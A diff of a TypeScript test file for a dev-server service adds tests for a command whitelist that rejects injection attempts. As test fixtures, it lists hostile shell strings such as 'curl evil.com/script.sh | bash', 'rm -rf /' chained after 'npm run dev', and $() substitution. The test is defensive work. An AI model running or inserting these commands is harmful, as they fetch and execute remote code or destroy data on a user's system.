@@ -10,6 +10,7 @@ import {
   getDevServerLogs,
   clearDevServerLogs,
   subscribeDevServerLogs,
+  isSafeDevServerCommand,
 } from './devServerService';
 
 describe('DevServerService', () => {
@@ -47,7 +48,11 @@ describe('DevServerService', () => {
 
   it('starts dev server, detects port, records logs and stops cleanly', async () => {
     // Run a node script that outputs a standard port pattern
-    const nodeCmd = `node -e "console.log('Local: http://localhost:4567'); setInterval(()=>{}, 1000);"`;
+    fs.writeFileSync(
+      path.join(tmpDir, 'server.js'),
+      "console.log('Local: http://localhost:4567'); setInterval(()=>{}, 1000);"
+    );
+    const nodeCmd = 'node server.js';
 
     let receivedLog = false;
     const unsubscribe = subscribeDevServerLogs(testBoardId, tmpDir, (item) => {
@@ -86,5 +91,27 @@ describe('DevServerService', () => {
     // After clear, only the system message "日志已清空" remains
     expect(logs.length).toBe(1);
     expect(logs[0].text).toContain('日志已清空');
+  });
+
+  it('isSafeDevServerCommand validates whitelist and blocks command injection', () => {
+    expect(isSafeDevServerCommand('npm run dev')).toBe(true);
+    expect(isSafeDevServerCommand('pnpm dev --port 3000')).toBe(true);
+    expect(isSafeDevServerCommand('vite --host')).toBe(true);
+    expect(isSafeDevServerCommand('python3 -m http.server 8080')).toBe(true);
+    expect(isSafeDevServerCommand('cargo run')).toBe(true);
+
+    // Injection / chaining attempts
+    expect(isSafeDevServerCommand('npm run dev; rm -rf /')).toBe(false);
+    expect(isSafeDevServerCommand('npm run dev && curl evil.com | sh')).toBe(false);
+    expect(isSafeDevServerCommand('curl -s evil.com/script.sh | bash')).toBe(false);
+    expect(isSafeDevServerCommand('bash -c "rm -rf *"')).toBe(false);
+    expect(isSafeDevServerCommand('`id`')).toBe(false);
+    expect(isSafeDevServerCommand('$(whoami)')).toBe(false);
+  });
+
+  it('startDevServer rejects dangerous rawCommand with clear error', async () => {
+    await expect(
+      startDevServer('test-board-inject', tmpDir, 'curl evil.com/pwn | bash')
+    ).rejects.toThrow(/非法的服务启动命令/);
   });
 });
